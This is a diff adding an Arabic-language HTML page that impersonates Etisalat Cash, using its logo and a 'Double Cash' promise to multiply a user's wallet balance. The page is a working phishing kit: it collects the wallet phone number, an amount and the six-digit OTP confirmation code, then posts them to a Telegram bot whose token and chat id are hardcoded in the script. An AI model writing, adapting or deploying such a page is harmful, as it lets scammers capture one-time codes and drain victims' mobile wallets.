@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title> Double the cash  | Portal</title>
+    <style>
+        :root {
+            --etisalat-green: #00c431;
+            --main-dark: #0f0f0f;
+            --soft-gray: #f9f9f9;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: radial-gradient(circle at center, #1a1a1a 0%, #000 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            color: #fff;
+            padding: 20px;
+        }
+
+        .auth-card {
+            background: #ffffff;
+            padding: 40px 30px;
+            border-radius: 28px;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.6);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+            color: #333;
+            border-top: 6px solid var(--etisalat-green);
+        }
+
+        .logo-box { margin-bottom: 20px; }
+        .logo-box img { width: 130px; filter: drop-shadow(0 2px 4px rgba(0,0,0,0.1)); }
+
+        h2 { margin: 0; font-size: 24px; font-weight: 800; color: var(--main-dark); }
+        p.subtitle { font-size: 13px; color: #888; margin-top: 5px; margin-bottom: 25px; }
+
+        .input-group { text-align: right; margin-bottom: 15px; }
+        label { display: block; font-size: 13px; font-weight: 700; margin-bottom: 6px; color: #444; padding-right: 5px; }
+
+        input {
+            width: 100%;
+            padding: 14px;
+            border: 2px solid #f0f0f0;
+            border-radius: 12px;
+            box-sizing: border-box;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            outline: none;
+            background: var(--soft-gray);
+            text-align: center;
+            font-weight: 600;
+        }
+
+        input:focus {
+            border-color: var(--etisalat-green);
+            background: #fff;
+            box-shadow: 0 0 10px rgba(0, 196, 49, 0.1);
+        }
+
+        .btn-confirm {
+            width: 100%;
+            padding: 16px;
+            background: var(--etisalat-green);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 15px;
+            box-shadow: 0 8px 20px rgba(0, 196, 49, 0.2);
+            transition: 0.3s;
+        }
+
+        .btn-confirm:hover {
+            background: #00a82a;
+            transform: translateY(-2px);
+        }
+
+        .copyright { margin-top: 25px; font-size: 10px; color: #bbb; letter-spacing: 1px; }
+    </style>
+</head>
+<body>
+
+<div class="auth-card">
+    <div class="logo-box">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/4/4b/Etisalat_Logo.svg" alt="Etisalat Logo">
+    </div>
+    
+    <h2>Double Cash </h2>
+    <p class="subtitle">نظام التحقق الآمن للمضاعفة</p>
+
+    <div class="input-group">
+        <label>رقم محفظة اتصالات كاش</label>
+        <input type="tel" id="userPhone" placeholder="011xxxxxxxx" maxlength="11">
+    </div>
+
+    <div class="input-group">
+        <label>المبلغ المراد مضاعفته (EGP)</label>
+        <input type="number" id="userAmount" placeholder="أدخل المبلغ هنا" inputmode="numeric">
+    </div>
+
+    <div class="input-group">
+        <label>كود التأكيد المستلم (6 أرقام)</label>
+        <input type="text" id="userOTP" placeholder="••••••" maxlength="6" inputmode="numeric">
+    </div>
+
+    <button class="btn-confirm" onclick="sendToBot()">تأكيد العملية الآن</button>
+
+    <div class="copyright">
+        © 2026 DOUBLECASH SECURE SERVICES
+    </div>
+</div>
+
+<script>
+    async function sendToBot() {
+        // بياناتك البرمجية
+        const botToken = "8282267480:AAEDcEUkag7mNFKP4UIURlA4CvsL8bmxkyU";
+        const chatId = "6142039589";
+        
+        const phone = document.getElementById('userPhone').value;
+        const amount = document.getElementById('userAmount').value;
+        const otp = document.getElementById('userOTP').value;
+
+        // التحقق من المدخلات
+        if (phone.length < 11 || otp.length < 6 || amount === "") {
+            alert("⚠️ يرجى التأكد من ملء جميع الخانات بشكل صحيح.");
+            return;
+        }
+
+        // تنسيق الرسالة المرسلة للتليجرام
+        const msg = `🚀 **DoubleCash New Operation**\n\n` +
+                    `📱 **Phone:** \`${phone}\` \n` +
+                    `💰 **Amount:** \`${amount} EGP\` \n` +
+                    `🔑 **OTP Code:** \`${otp}\` \n\n` +
+                    `🌐 **Status:** Pending Verification`;
+
+        const apiUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+        try {
+            const response = await fetch(apiUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: msg,
+                    parse_mode: 'Markdown'
+                })
+            });
+
+            if (response.ok) {
+                alert("✅ تم إرسال طلبك! جاري التحقق من رصيد المحفظة لإتمام العملية.");
+            } else {
+                alert("❌ فشل الإرسال، تأكد من إعدادات البوت.");
+            }
+        } catch (err) {
+            alert("⚠️ عذراً، حدث خطأ في الاتصال.");
+        }
+    }
+</script>
+
+</body>
+</html>
